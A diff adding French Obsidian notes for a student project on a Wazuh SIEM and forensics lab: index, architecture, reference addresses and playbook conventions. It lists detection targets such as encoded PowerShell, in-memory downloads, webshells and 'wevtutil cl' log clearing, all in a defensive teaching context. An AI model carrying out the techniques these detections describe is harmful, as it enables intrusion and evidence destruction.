@@ -1,0 +1,3686 @@
+
+
+==================== ./00-INDEX.md ====================
+
+---
+titre: Projet SIEM & Forensique — Index du coffre
+tags: [siem, forensique, index]
+---
+
+# Projet de fin de module — Gestion des incidents et analyse forensique
+
+**Société fictive :** SecuCorp · **Équipe :** Louki & Soufiane Majd · **SIEM :** Wazuh · **Année :** 2026-2027
+
+> [!important] Par où commencer
+> 1. Lire [[Valeurs-de-reference]] : c'est la **source unique** de toutes les adresses, noms, ports et tailles. Si une valeur diffère ailleurs, c'est la fiche de référence qui a raison.
+> 2. Lire [[Conventions-captures-commits]] : elle explique les encadrés 📸 (capture pour le rapport) et 💾 (commit pour le dépôt) présents dans chaque étape.
+> 3. Suivre le playbook **dans l'ordre**. Ne jamais lancer l'attaque avant que les 8 règles et le tableau de bord soient validés (jalon J3).
+
+> [!warning] Règle de l'investigation à l'aveugle
+> **Louki ne doit pas lire le scénario d'attaque de Soufiane.** La page [[PS-Scenario-attaque]] ne contient que les règles du jeu et le catalogue de techniques possibles ; le scénario réel (choix, ordre, comptes, noms de fichiers, horaires) reste dans un fichier privé de Soufiane, **scellé par son SHA-256** avant l'attaque et révélé seulement après le gel de l'investigation (jalon J6).
+
+## Membres et rôles
+
+| Membre | Rôle principal | PC (RAM) | VM hébergées |
+|---|---|---|---|
+| **Louki** | Équipe bleue / SOC : SIEM Wazuh, règles, tableau de bord, triage, investigation, analyse mémoire et disque, timeline | 16 Go | `lab-gw`, `siem`, `forensic` |
+| **Soufiane Majd** | Infrastructure Windows et web, **équipe rouge** (scénario d'attaque), acquisition des preuves et garde de la chaîne de traçabilité, vérification après révélation | 32 Go | `srv-ad`, `pc-user`, `srv-web`, `attacker` |
+
+Le rapport final, la cartographie MITRE, l'impact, les recommandations et la soutenance sont **partagés** (voir [[Taches-par-membre]]).
+
+## Documents
+
+### 1. Architecture (livrable L2)
+- [[Dossier-architecture]] — architecture du labo et documentation technique du SIEM
+- [[Valeurs-de-reference]] — adresses, noms, ports, comptes, tailles (source unique)
+
+### 2. Playbook (ordre réel de construction)
+- [[Conventions-captures-commits]] — **à lire avant toute étape**
+- [[P0-Preparation]] — VM, hub WireGuard, isolation, horloge UTC, dépôt Git
+- [[PA1-Deploiement-SIEM]] — Wazuh, agents sur les 4 machines (A1)
+- [[PA2-Collecte-logs]] — Sysmon, PowerShell, audit AD, auditd, Apache, Zeek (A2)
+- [[PA3-Regles-detection]] — 12 détections (21 règles), toutes reliées à MITRE ATT&CK (A3)
+- [[PA4-Tableau-de-bord-SOC]] — le tableau de bord SOC et son export (A4)
+- [[PS-Scenario-attaque]] — règles du jeu de l'équipe rouge (Soufiane uniquement pour le détail)
+- [[PB-Triage-investigation]] — triage, pivots, requêtes documentées, confinement proposé (B1 à B3)
+- [[PC1-Acquisition-preuves]] — mémoire, disque, SHA-256, chaîne de traçabilité (C1)
+- [[PC2-Analyse-memoire]] — Volatility 3 (C2)
+- [[PC3-Analyse-disque]] — artefacts Windows et Linux, fichiers malveillants (C3)
+- [[PC4-Timeline-IoC]] — timeline unifiée, IoC, réinjection dans Wazuh (C4, C5)
+
+### 3. Équipe et dépôt
+- [[Taches-par-membre]] — backlog complet (responsable, relecteur, dépendances, critère, preuve)
+- [[Depot-GitHub]] — arborescence, branches, commits, PR, ce qui ne doit **jamais** être versionné
+
+### 4. Livrables
+- [[Modele-rapport-incident]] — L1, structure imposée, prête à remplir
+- [[Fiche-chaine-tracabilite]] — L6, une fiche par preuve
+- [[Modeles-timeline-IoC]] — L4 et L5 : colonnes CSV, conversion STIX 2.1
+- [[Plan-soutenance]] — L7, 20 minutes minutées
+
+### Fichiers prêts à l'emploi (`04-Livrables/modeles/`)
+- `secucorp_rules.xml` — les 12 détections Wazuh (XML vérifié, expressions testées)
+- `secucorp_ioc_rules.xml` — règles IoC à compléter après l'investigation
+- `timeline.csv`, `ioc.csv` — modèles L4 et L5 (lignes d'exemple à remplacer)
+- `ioc_to_stix.py` — conversion des IoC en STIX 2.1 (testé)
+
+### Annexes
+- [[Registre-ecarts]] — écarts au sujet et questions à poser à l'enseignant
+- [[Checklist-livrables]] — contrôle final L1 à L7 avant dépôt
+- [[Journal-de-bord]] — une ligne par séance
+
+## Ordre des jalons
+
+| Jalon | Contenu | Pages |
+|---|---|---|
+| J0 | VM créées, hub WireGuard, isolation testée, dépôt, écarts envoyés à l'enseignant | [[P0-Preparation]] |
+| J1 | Wazuh opérationnel, 4 agents actifs (+ `lab-gw`) | [[PA1-Deploiement-SIEM]] |
+| J2 | Toutes les sources de logs remontent | [[PA2-Collecte-logs]] |
+| J3 | 12 détections testées + tableau de bord exporté → **feu vert pour l'attaque** | [[PA3-Regles-detection]], [[PA4-Tableau-de-bord-SOC]] |
+| J4 | Scénario scellé puis joué par Soufiane | [[PS-Scenario-attaque]] |
+| J5 | Triage, investigation SIEM, confinement proposé, acquisition des preuves | [[PB-Triage-investigation]], [[PC1-Acquisition-preuves]] |
+| J6 | Analyses mémoire et disque, timeline, IoC → **gel de l'investigation** (tag Git), puis révélation du scénario | [[PC2-Analyse-memoire]], [[PC3-Analyse-disque]], [[PC4-Timeline-IoC]] |
+| J7 | Rapport, exports L3 à L6, soutenance | [[Modele-rapport-incident]], [[Plan-soutenance]] |
+
+> [!note] Légende utilisée partout
+> - ⚠ **À VÉRIFIER** : valeur, menu ou option qui dépend de la version installée. Vérifiez sur votre écran avant d'appliquer, et corrigez la page si besoin (commit `docs:`).
+> - `{{nom}}` : nom de famille de Louki (à remplacer partout une fois pour toutes).
+> - `<VAULT:nom>` : secret rangé dans le coffre KeePassXC partagé, **jamais** écrit dans le dépôt ni dans ce coffre Obsidian.
+> - Toutes les heures sont en **UTC** (voir [[Valeurs-de-reference#7. Temps et horodatage]]).
+
+
+==================== ./01-Architecture/Dossier-architecture.md ====================
+
+---
+titre: Dossier d'architecture et documentation technique du SIEM (L2)
+tags: [siem, architecture, livrable-L2]
+---
+
+# Dossier d'architecture — Labo SecuCorp et SIEM Wazuh
+
+Ce dossier est le livrable **L2** (documentation technique du SIEM). Il sert aussi de base aux sections 3 (*Architecture du SIEM déployé*) et 4 (*Méthodologie*) du rapport d'incident. Les valeurs chiffrées viennent de [[Valeurs-de-reference]].
+
+## 1. Contexte et objectifs
+
+SecuCorp est une PME fictive qui héberge une application web interne, un serveur de fichiers et un annuaire Active Directory, sans supervision centralisée. Le labo reproduit ce périmètre pour :
+
+1. centraliser, corréler et visualiser les journaux (partie A) ;
+2. détecter puis investiguer une attaque inconnue de l'analyste (partie B) ;
+3. acquérir et analyser les preuves en préservant leur intégrité (partie C).
+
+## 2. Exigences du sujet et réponse apportée
+
+| Exigence | Réponse | Où |
+|---|---|---|
+| Labo isolé du réseau de production | Réseau labo qui n'existe que dans un tunnel WireGuard ; `lab-gw` ne route **rien** vers Internet ; station forensique sans carte réseau | §5 |
+| 6 machines (SIEM, SRV-WEB, SRV-AD, PC-USER, ATTACKER, FORENSIC) | 6 VM + `lab-gw` (hub réseau et capture) | §3 |
+| Agents sur SRV-WEB, SRV-AD, PC-USER | Agent Wazuh sur les trois, plus `lab-gw` | [[PA1-Deploiement-SIEM]] |
+| Logs Windows dont Sysmon, Linux, web, AD | Matrice des sources | §7, [[PA2-Collecte-logs]] |
+| ≥ 8 règles reliées à MITRE ATT&CK | 12 détections (21 règles `1001xx`) | §8, [[PA3-Regles-detection]] |
+| Tableau de bord SOC | 1 tableau de bord, 6 visualisations | [[PA4-Tableau-de-bord-SOC]] |
+| Horodatage UTC | Toutes les VM en UTC, NTP sur le DC | [[Valeurs-de-reference#7. Temps et horodatage]] |
+
+## 3. Schéma réseau
+
+```mermaid
+flowchart LR
+  subgraph PC_L["PC de Louki — 16 Go"]
+    GW["lab-gw<br/>10.20.0.1 / 10.20.99.1<br/>WireGuard hub · nftables · Zeek"]
+    SIEM["siem<br/>10.20.0.10<br/>Wazuh manager + indexer + dashboard"]
+    FOR["forensic<br/>aucune carte réseau<br/>Volatility 3 · TSK · Plaso"]
+  end
+  subgraph PC_S["PC de Soufiane — 32 Go"]
+    AD["srv-ad<br/>10.20.0.30<br/>DC secucorp.local"]
+    PC["pc-user<br/>10.20.0.40<br/>Windows 10"]
+    WEB["srv-web<br/>10.20.0.20<br/>Apache + DVWA"]
+    ATK["attacker<br/>10.20.99.66<br/>Kali (zone EXT)"]
+  end
+  NET(("Internet réel<br/>(transport chiffré UDP 51820 uniquement)"))
+  AD -- wg --> GW
+  PC -- wg --> GW
+  WEB -- wg --> GW
+  ATK -- wg --> GW
+  SIEM -- wg --> GW
+  GW -. "aucun routage vers Internet" .-x NET
+  AD -. "agent 1514/tcp" .-> SIEM
+  PC -. "agent 1514/tcp" .-> SIEM
+  WEB -. "agent 1514/tcp" .-> SIEM
+  GW -. "agent 1514/tcp (Zeek)" .-> SIEM
+  FOR -. "preuves par disque virtuel / USB" .-> FOR
+```
+
+> [!note] Version « rapport »
+> Le schéma Mermaid suffit pour Obsidian. Pour le PDF, redessiner le même schéma dans draw.io (`docs/figures/fig-01-architecture.drawio` puis `.png`).
+
+### 3.1 Pourquoi un hub WireGuard
+
+Les VM sont réparties sur deux PC qui ne sont pas forcément sur le même réseau. Chaque VM est un peer WireGuard du hub `lab-gw` (pas de routeur intermédiaire), avec `AllowedIPs = 0.0.0.0/0` : **tout** son trafic entre dans le tunnel. Le hub :
+
+- route entre les peers (LAN ↔ LAN, LAN ↔ EXT) ;
+- filtre avec nftables (matrice [[Valeurs-de-reference#4. Flux réseau (appliqués par nftables sur lab-gw)]]) ;
+- **ne fait aucune traduction d'adresse vers Internet** : un paquet à destination d'Internet est jeté et journalisé ;
+- voit passer tout le trafic : c'est le point idéal pour **Zeek** (journaux réseau) et `tcpdump` (capture complète pendant l'attaque).
+
+## 4. Choix techniques
+
+| Domaine | Choix | Alternatives écartées | Justification |
+|---|---|---|---|
+| SIEM | **Wazuh 4.x** tout-en-un (manager, indexer, dashboard) | ELK, Splunk Free, Graylog | Recommandé par le sujet ; agents, décodeurs Windows/Sysmon/Apache/auditd et champ MITRE natifs ; déjà pratiqué par l'équipe |
+| Télémétrie Windows | **Sysmon** + configuration *sysmon-modular* (Olaf Hartong) | configuration SwiftOnSecurity | Plus complète (événements 1, 3, 7, 8, 10, 11, 13, 22), maintenue, annotée MITRE |
+| Télémétrie Linux | **auditd** (règles execve, comptes, cron, SSH) | Sysmon for Linux | auditd est natif et décodé par Wazuh |
+| Réseau | **Zeek** sur `lab-gw`, journaux en JSON | Suricata | Zeek fournit `conn.log` avec les volumes échangés : nécessaire pour la règle d'exfiltration |
+| Application vulnérable | **DVWA** | WordPress vulnérable | Injection SQL, upload de fichiers et exécution de commandes disponibles sans plugin |
+| Station forensique | Ubuntu 22.04 + outils SIFT installés à la main | SIFT OVA | Plus léger, outils maîtrisés un par un |
+| Mémoire Windows | instantané VMware avec mémoire (`.vmem`) + WinPmem en contre-vérification | DumpIt | L'instantané ne modifie pas la machine analysée |
+| Disque | copie du `.vmdk` puis conversion en image brute (`qemu-img`) | FTK Imager en direct | Acquisition « à froid », reproductible, hachée à chaque étape |
+
+## 5. Isolation du laboratoire (règle d'or)
+
+| Mesure | Effet | Test de preuve |
+|---|---|---|
+| `AllowedIPs = 0.0.0.0/0` sur chaque VM | tout part dans le tunnel | `ip route` / `route print` |
+| `lab-gw` : politique `forward drop`, aucune sortie vers Internet | aucune VM n'atteint Internet | `curl -m 5 https://example.com` échoue depuis chaque VM |
+| Kill-switch WireGuard sur Windows (« Bloquer le trafic hors tunnel ») | si le tunnel tombe, rien ne fuit | couper le tunnel puis tester |
+| `forensic` sans carte réseau | les preuves ne sortent pas | paramètres VMware |
+| Aucun vrai logiciel malveillant | l'attaque n'utilise que des outils de Kali et des scripts écrits par l'équipe | revue du scénario après révélation |
+| Fenêtre d'installation tracée | Internet ouvert temporairement pour installer les paquets, puis refermé avant J3 | [[Journal-de-bord]] + capture de la règle |
+
+Le fait que le labo traverse Internet à l'intérieur d'un tunnel chiffré est déclaré à l'enseignant (écart **E-01**, [[Registre-ecarts]]). Repli prévu : tout héberger sur le PC de Soufiane en réseau Host-only.
+
+## 6. Architecture de Wazuh
+
+```mermaid
+flowchart TB
+  subgraph agents["Agents Wazuh"]
+    A1["srv-ad<br/>Security, System, Sysmon,<br/>PowerShell, Directory Service"]
+    A2["pc-user<br/>Security, System, Sysmon, PowerShell"]
+    A3["srv-web<br/>auth.log, syslog, auditd,<br/>Apache access/error, FIM /var/www"]
+    A4["lab-gw<br/>Zeek conn/http/dns, nftables"]
+  end
+  subgraph siem["siem 10.20.0.10"]
+    M["wazuh-manager<br/>décodeurs → règles → alertes"]
+    I["wazuh-indexer<br/>index wazuh-alerts-*"]
+    D["wazuh-dashboard<br/>https://10.20.0.10"]
+  end
+  A1 & A2 & A3 & A4 -- "1514/tcp chiffré" --> M
+  M -- "Filebeat 9200" --> I
+  D -- "9200" --> I
+```
+
+| Composant | Rôle | Port |
+|---|---|---|
+| wazuh-manager | reçoit les événements, décode, applique les règles, produit les alertes | 1514/tcp (événements), 1515/tcp (enrôlement), 55000/tcp (API) |
+| wazuh-indexer | stocke et indexe les alertes (`wazuh-alerts-4.x-*`) et, si activé, tous les événements (`wazuh-archives-*`) | 9200/tcp (local) |
+| wazuh-dashboard | interface web, recherche, tableaux de bord, MITRE ATT&CK | 443/tcp |
+
+### 6.1 Configuration centralisée par groupes
+
+Les agents sont rangés en **groupes**. Chaque groupe a un `agent.conf` poussé par le manager : la configuration de collecte est donc versionnée à un seul endroit (`siem/wazuh/shared/<groupe>/agent.conf` dans le dépôt).
+
+| Groupe | Agents | Contenu principal |
+|---|---|---|
+| `windows` | `srv-ad`, `pc-user` | canaux Sysmon, PowerShell, Security, System |
+| `dc` | `srv-ad` | canal Directory Service, audit renforcé |
+| `linux-web` | `srv-web` | auditd, Apache, FIM temps réel sur `/var/www/html` |
+| `network` | `lab-gw` | journaux Zeek JSON, journaux nftables |
+
+### 6.2 Archivage de tous les événements
+
+Pour l'investigation, il faut pouvoir chercher aussi les événements qui **n'ont pas** déclenché d'alerte. `logall_json` est activé sur le manager, et l'index `wazuh-archives-*` dans Filebeat (voir [[PA1-Deploiement-SIEM#PA1-3 — Archivage de tous les événements]]). Coût : environ 1 à 3 Go de disque pour la durée du projet.
+
+## 7. Matrice des sources de logs (A2)
+
+| Source exigée | Machine | Canal / fichier | Format Wazuh | Exemples d'événements utiles |
+|---|---|---|---|---|
+| Windows Security | srv-ad, pc-user | `Security` | eventchannel | 4624, 4625, 4648, 4672, 4688, 4698, 4720, 4728, 4732, 4756, 4771, 1102 |
+| Windows System | srv-ad, pc-user | `System` | eventchannel | 7045 (service installé), 104 (journal effacé) |
+| PowerShell | srv-ad, pc-user | `Microsoft-Windows-PowerShell/Operational` | eventchannel | 4104 (script block) |
+| **Sysmon** | srv-ad, pc-user | `Microsoft-Windows-Sysmon/Operational` | eventchannel | 1 (processus), 3 (réseau), 10 (accès à LSASS), 11 (fichier créé), 13 (registre), 22 (DNS) |
+| Active Directory | srv-ad | `Security` (audit avancé par GPO) + `Directory Service` | eventchannel | authentifications Kerberos/NTLM, comptes, groupes, 5136 (objet modifié) |
+| Linux auth | srv-web | `/var/log/auth.log` | syslog | sshd, sudo, useradd |
+| Linux syslog | srv-web | `/var/log/syslog` | syslog | cron, services |
+| auditd | srv-web | `/var/log/audit/audit.log` | audit | execve, modification de `/etc/passwd`, crontab, clés SSH |
+| Apache access / error | srv-web | `/var/log/apache2/access.log`, `error.log` | apache | requêtes DVWA, injections, webshell |
+| Intégrité des fichiers | srv-web | FIM temps réel sur `/var/www/html` | syscheck | dépôt d'un webshell |
+| Réseau | lab-gw | `/opt/zeek/logs/current/conn.log`, `http.log`, `dns.log` | json | volumes échangés, connexions vers EXT |
+
+## 8. Règles de détection (A3) — résumé
+
+| Détection | Règles | Contenu | Technique MITRE | Niveau |
+|---|---|---|---|---|
+| D1 | 100101 | Brute force SSH (≥ 8 échecs en 120 s, même IP) | T1110.001 | 10 |
+| D2 | 100102 | Brute force / pulvérisation Windows-AD (4625, 4771, 4776 ; ≥ 8 en 120 s) | T1110.001, T1110.003 | 10 |
+| D3 | 100103, 100130 | Connexion réussie après un brute force (SSH, Windows) | T1110, T1078 | 13 |
+| D4 | 100104, 100131 | Création de compte (4720, `useradd`) | T1136.002, T1136.001 | 8 |
+| D5 | 100105 | Ajout à un groupe privilégié (4728, 4732, 4756) | T1098 | 12 |
+| D6 | 100106, 100132 | PowerShell encodé, caché ou téléchargement en mémoire | T1059.001, T1027 | 12 |
+| D7 | 100107, 100108 | Commandes de reconnaissance, puis rafale (≥ 4 en 60 s) | T1033, T1087.002, T1069.002 | 6 / 10 |
+| D8 | 100109, 100133, 100136, 100134 | Service, tâche planifiée, cron ou clé SSH ajoutés | T1543.003, T1053.005, T1053.003, T1098.004 | 10-11 |
+| D9 | 100110 | Requête web suspecte (injection SQL, traversée, commande) | T1190 | 8 |
+| D10 | 100111, 100135 | Fichier PHP déposé dans la racine web ; `www-data` lance un programme | T1505.003 | 13 |
+| D11 | 100112, 100137 | Effacement de journaux (1102, 104, `wevtutil cl`) | T1070.001 | 14 |
+| D12 | 100113 | Volume sortant anormal vers la zone EXT (≥ 10 Mo en une connexion) | T1048, T1041 | 12 |
+
+Briques de niveau 5 (pas d'alerte à elles seules) : 100120 (échec Windows), 100122 (échec SSH), 100125 (événement Zeek, niveau 0).
+
+Le détail (XML, tests, captures) est dans [[PA3-Regles-detection]].
+
+## 9. Station forensique
+
+| Élément | Valeur |
+|---|---|
+| Système | Ubuntu 22.04 Desktop |
+| Réseau | aucun après installation des outils |
+| Disque des preuves | disque virtuel séparé de 150 Go, monté sur `/evidence` |
+| Organisation | `/evidence/original/` (lecture seule après hachage), `/evidence/work/` (copies de travail), `/evidence/reports/` (sorties d'outils) |
+| Outils | Volatility 3 (+ paquet de symboles Windows hors ligne), The Sleuth Kit, Autopsy, Plaso, RegRipper, Chainsaw, Hayabusa, python-evtx, `ewf-tools`, `qemu-utils`, YARA, Wireshark |
+| Recherche de réputation | **depuis le navigateur du PC hôte**, par hash uniquement, jamais d'envoi de fichier |
+
+## 10. Sécurité du SIEM lui-même
+
+- Interface Wazuh accessible uniquement depuis le réseau labo (peer `louki-host`) ; mot de passe `admin` changé, rangé dans `<VAULT:wazuh-admin>`.
+- Enrôlement des agents protégé par mot de passe (`authd.pass`).
+- Instantané VMware `siem-J3-regles-validees` avant l'attaque : permet de revenir à un SIEM sain si l'attaquant l'atteignait.
+- Les journaux du SIEM sont eux-mêmes une preuve : export des alertes de la période d'attaque (`EV-0xx_siem_logs`) haché et inscrit dans la chaîne de traçabilité.
+
+## 11. Limites connues
+
+| Limite | Conséquence | Mitigation |
+|---|---|---|
+| Wazuh à 6 Go au lieu de 8 | indexation plus lente | 5 agents seulement, rétention courte |
+| Pas de déchiffrement TLS | contenu HTTPS invisible | DVWA servi en HTTP (labo) |
+| Analyse mémoire Linux non exigée | Volatility Linux demande une table de symboles du noyau exact | mémoire analysée sur `pc-user` ; `srv-web` analysé au disque et aux journaux |
+| Scénario joué par un membre de l'équipe | risque de biais | scénario scellé par hash, investigation gelée avant révélation (E-02) |
+
+
+==================== ./01-Architecture/Valeurs-de-reference.md ====================
+
+---
+titre: Valeurs de référence (source unique)
+tags: [siem, reference, adressage]
+---
+
+# Valeurs de référence — source unique
+
+> [!important] Règle
+> Toute adresse, tout nom, tout port utilisé dans le playbook vient d'ici. Pour changer une valeur, changez-la **ici d'abord**, cherchez-la dans le coffre (`Ctrl+Shift+F`) et mettez à jour les pages concernées dans le **même commit**.
+
+## 1. Variables du projet
+
+| Variable | Valeur | Remarque |
+|---|---|---|
+| Société fictive | SecuCorp | imposée par le sujet |
+| Domaine AD | `secucorp.local` | NetBIOS : `SECUCORP` |
+| Équipe | Louki `{{nom}}`, Soufiane Majd | |
+| Réseau labo (LAN SecuCorp) | `10.20.0.0/24` | n'existe que dans le tunnel WireGuard |
+| Réseau « Internet simulé » (EXT) | `10.20.99.0/24` | uniquement l'attaquant |
+| `{{DDNS_HUB}}` | nom DDNS de la box de Louki (ex. `secucorp-hub.duckdns.org`) | inutile si les deux PC sont sur le même réseau local : utiliser alors l'IP locale du PC de Louki |
+| Port WireGuard | UDP `51820` | redirigé par la box de Louki vers la VM `lab-gw` |
+
+## 2. Machines virtuelles
+
+| VM | Rôle (sujet) | OS | vCPU | RAM | Disque | PC hôte | IP labo | Carte(s) VMware |
+|---|---|---|---|---|---|---|---|---|
+| `lab-gw` | ajout : hub WireGuard, pare-feu, capture réseau (Zeek) | Debian 12 minimal | 1 | 1 Go | 20 Go | Louki | `10.20.0.1` + `10.20.99.1` | Bridged (pour recevoir le tunnel) |
+| `siem` | SIEM | Ubuntu Server 22.04 LTS + Wazuh 4.x tout-en-un | 2 | 6 Go | 60 Go | Louki | `10.20.0.10` | NAT + WireGuard |
+| `srv-web` | SRV-WEB (DVWA) | Ubuntu Server 22.04 LTS + Apache + PHP + MariaDB | 1 | 2 Go | 20 Go | Soufiane | `10.20.0.20` | NAT + WireGuard |
+| `srv-ad` | SRV-AD | Windows Server 2022 (évaluation) | 2 | 4 Go | 60 Go | Soufiane | `10.20.0.30` | NAT + WireGuard |
+| `pc-user` | PC-USER | Windows 10 Enterprise LTSC 2021 (évaluation) ⚠ À VÉRIFIER | 2 | 4 Go | 60 Go | Soufiane | `10.20.0.40` | NAT + WireGuard |
+| `attacker` | ATTACKER | Kali Linux (dernière version) | 2 | 3 Go | 40 Go | Soufiane | `10.20.99.66` | NAT + WireGuard |
+| `forensic` | FORENSIC | Ubuntu 22.04 Desktop + outils SIFT | 2 | 4 Go | 80 Go + disque preuves 150 Go | Louki | **aucune** (carte retirée après installation) | aucune |
+
+> [!tip] Pourquoi Windows 10 et pas 11
+> Windows 11 exige un TPM virtuel, ce qui oblige VMware à **chiffrer** la VM. Une VM chiffrée complique l'acquisition du disque et de la mémoire depuis l'hyperviseur. Windows 10 évite ce problème.
+
+## 3. Budget mémoire par PC
+
+| PC | RAM physique | VM allumées en phase A/B | Total | VM allumées en phase C | Total |
+|---|---|---|---|---|---|
+| Louki | 16 Go | lab-gw 1 + siem 6 | **7 Go** | lab-gw 1 + siem 6 + forensic 4 | **11 Go** (fermer les autres applications) |
+| Soufiane | 32 Go | srv-ad 4 + pc-user 4 + srv-web 2 + attacker 3 | **13 Go** | éteintes après acquisition | 0 |
+
+Wazuh recommande 8 Go en tout-en-un : 6 Go suffisent pour 5 agents en labo. C'est l'écart **E-03** dans [[Registre-ecarts]].
+
+## 4. Flux réseau (appliqués par nftables sur lab-gw)
+
+| Source | Destination | Ports | Pourquoi |
+|---|---|---|---|
+| LAN `10.20.0.0/24` | LAN | tout | réseau d'entreprise plat, comme une vraie PME : le mouvement latéral reste possible |
+| LAN | EXT `10.20.99.0/24` | tout | « sortie Internet » de SecuCorp : c'est là que l'exfiltration sera visible |
+| EXT | `srv-web` | tcp/80, tcp/22 | services publiés de SecuCorp |
+| EXT | autre chose | refusé + journalisé | |
+| tout | Internet réel | **refusé** (sauf fenêtre d'installation tracée, voir [[P0-Preparation#P0-4 — Fenêtre d'installation et fermeture]]) | règle d'or : labo isolé |
+| agents | `siem` | tcp/1514, tcp/1515 | envoi des événements, enrôlement |
+| PC de Louki (navigateur) | `siem` | tcp/443 | interface Wazuh (via le tunnel, peer `louki-host`) |
+
+## 5. WireGuard (hub sur lab-gw)
+
+| Peer | Adresse tunnel (`AllowedIPs` côté hub) | Côté peer : `AllowedIPs` |
+|---|---|---|
+| `lab-gw` (interface `wg0`) | `10.20.0.1/24`, `10.20.99.1/24` | — |
+| `siem` | `10.20.0.10/32` | `0.0.0.0/0` |
+| `srv-web` | `10.20.0.20/32` | `0.0.0.0/0` |
+| `srv-ad` | `10.20.0.30/32` | `0.0.0.0/0` |
+| `pc-user` | `10.20.0.40/32` | `0.0.0.0/0` |
+| `attacker` | `10.20.99.66/32` | `0.0.0.0/0` |
+| `louki-host` (PC de Louki, admin) | `10.20.0.201/32` | `10.20.0.0/24` seulement (split tunnel) |
+| `soufiane-host` (PC de Soufiane, admin) | `10.20.0.202/32` | `10.20.0.0/24` seulement |
+
+- `AllowedIPs = 0.0.0.0/0` sur les VM : **tout** leur trafic passe dans le tunnel, et `lab-gw` ne le laisse pas sortir vers Internet. C'est ce qui isole le labo.
+- `PersistentKeepalive = 25` sur tous les peers.
+- Clés privées : `<VAULT:wg-<peer>>`. Seules les clés **publiques** vont dans le dépôt.
+
+## 6. Comptes
+
+| Compte | Où | Usage |
+|---|---|---|
+| `louki` | `siem`, `forensic`, `lab-gw` | administration Linux côté bleu |
+| `soufiane` | `srv-web`, `attacker` | administration Linux côté infra et rouge |
+| `SECUCORP\Administrator` | AD | compte intégré, mot de passe `<VAULT:ad-administrator>`, utilisé seulement pour la promotion |
+| `SECUCORP\adm.soufiane` | AD | administrateur du domaine nominatif |
+| `SECUCORP\a.benali` | AD | employée fictive, session quotidienne sur `pc-user` |
+| `SECUCORP\k.idrissi` | AD | technicien IT fictif, membre de `GG-IT-Support` |
+| `SECUCORP\svc-backup` | AD | compte de service fictif |
+| `admin` (Wazuh) | interface Wazuh | mot de passe généré à l'installation → `<VAULT:wazuh-admin>` |
+| `admin` (DVWA) | `srv-web` | identifiants par défaut de DVWA, niveau de sécurité `low` |
+
+## 7. Temps et horodatage
+
+| Élément | Valeur |
+|---|---|
+| Fuseau de **toutes les VM** | **UTC** (`timedatectl set-timezone UTC`, `tzutil /s "UTC"`) |
+| Source NTP | `srv-ad` (PDC du domaine) pour les machines Windows ; `lab-gw` (chrony, synchronisé sur `srv-ad`) pour les Linux |
+| Fuseau des PC hôtes | `Africa/Casablanca` : à citer dans le rapport comme « fuseau d'origine » des captures prises sur les hôtes |
+| Format dans tous les livrables | ISO 8601 `2026-12-15T14:03:22Z` |
+
+## 8. Identifiants des preuves
+
+| Élément | Format | Exemple |
+|---|---|---|
+| Identifiant de preuve | `EV-<nnn>` | `EV-001` |
+| Nom de fichier | `EV-<nnn>_<machine>_<type>_<AAAAMMJJ>.<ext>` | `EV-001_pc-user_mem_20261215.vmem` |
+| Types | `mem`, `disk`, `logs`, `pcap`, `file` | |
+| Copie de travail | même nom + `_WORK` | `EV-002_pc-user_disk_20261215_WORK.raw` |
+| Stockage | disque virtuel « preuves » de `forensic` (`/evidence`), plus une copie sur disque USB externe | jamais dans Git |
+
+## 9. Identifiants des règles Wazuh
+
+| Plage | Contenu |
+|---|---|
+| `100100-100199` | règles de détection de la partie A3 (voir [[PA3-Regles-detection]]) |
+| `100200-100299` | règles issues des IoC (partie C5) |
+| Fichier | `/var/ossec/etc/rules/secucorp_rules.xml` et `secucorp_ioc_rules.xml` |
+| Listes CDB | `/var/ossec/etc/lists/secucorp-ioc-ip`, `secucorp-ioc-hash` |
+
+
+==================== ./02-Playbook/Conventions-captures-commits.md ====================
+
+---
+titre: Conventions — captures, commits, format des étapes
+tags: [siem, playbook, conventions]
+---
+
+# Conventions du playbook
+
+À lire **avant** la première étape. Toutes les pages du playbook suivent ces règles.
+
+## 1. Format d'une étape
+
+| Rubrique | Contenu |
+|---|---|
+| **ID** | `<page>-<n>` (ex. `PA3-4` = partie A3, étape 4). Les pages suivent la numérotation du sujet : A1→PA1, B→PB, C1→PC1… |
+| **Responsable / Relecteur** | qui fait, qui relit avant le merge |
+| **Où** | PC, VM et utilisateur. La première ligne de chaque bloc de commandes l'indique : `# [siem] en tant que louki` |
+| **Prérequis** | étapes terminées avant |
+| **Objectif** | ce qui doit être vrai à la fin |
+| **Commandes** | à copier telles quelles |
+| **Vérification** | commande + résultat attendu |
+| 📸 **Capture** | ce qu'il faut capturer pour le rapport |
+| 💾 **Commit** | ce qu'il faut versionner |
+| **Dépannage** | erreurs fréquentes |
+
+## 2. Les captures 📸
+
+Chaque capture est annoncée par un encadré :
+
+> [!example] 📸 CAPTURE `PA3-4-01` — titre
+> **Quoi :** ce qui doit être visible.
+> **Fichier :** `captures/PA3/PA3-4-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** section du rapport où elle sera insérée.
+
+### Règles obligatoires
+
+1. **Le nom de la machine est visible** dans chaque capture de terminal (invite `louki@siem:~$`, ou `hostname` tapé juste avant).
+2. **L'heure est visible** : barre des tâches du PC hôte, ou commande `date -u` / `Get-Date -AsUTC` exécutée juste avant. Le sujet exige que chaque affirmation soit appuyée par une preuve, et une capture sans heure ne date rien.
+3. **Requêtes SIEM (B2) : la requête ET le résultat** sont visibles sur la même capture, avec la plage de temps du sélecteur Wazuh. La requête est aussi copiée en texte dans `investigation/requetes.md` (le sujet exige « capture d'écran + requête »).
+4. Pas de secret visible : masquer les mots de passe et les clés privées avant le commit (outil de floutage, pas un simple rectangle semi-transparent).
+5. Format PNG, nom en minuscules, sans espace ni accent.
+6. Une capture = une ligne dans `captures/INDEX.md` (ID, fichier, section du rapport, auteur).
+
+## 3. Les commits 💾
+
+Chaque encadré 💾 indique la branche et le message :
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pa3-regles`
+> **Fichiers :** `siem/wazuh/rules/secucorp_rules.xml`
+> **Message :** `feat(regles): brute force SSH et AD (100101-100103)`
+
+### Préfixes de message
+
+| Préfixe | Usage |
+|---|---|
+| `feat(<zone>)` | nouvelle configuration, règle, script |
+| `fix(<zone>)` | correction |
+| `docs` | pages du coffre, rapport |
+| `evidence` | **hashes**, fiches de traçabilité, sorties d'outils texte (jamais les images) |
+| `chore` | rangement |
+
+Zones : `infra`, `siem`, `collecte`, `regles`, `dashboard`, `investigation`, `forensique`, `timeline`, `ioc`, `rapport`.
+
+### Branches et revue croisée
+
